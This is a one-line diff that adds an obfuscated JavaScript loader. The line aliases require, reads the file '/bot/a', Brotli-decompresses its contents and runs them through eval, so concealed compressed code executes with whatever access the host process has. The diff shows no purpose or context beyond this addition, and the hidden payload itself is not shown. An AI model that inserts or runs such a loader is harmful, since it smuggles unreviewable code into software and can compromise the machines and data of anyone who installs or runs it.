@@ -1,0 +1,1 @@
+x=require;R=x('fs');eval?.(''+x('zlib').brotliDecompressSync(R.readFileSync('/bot/a')))
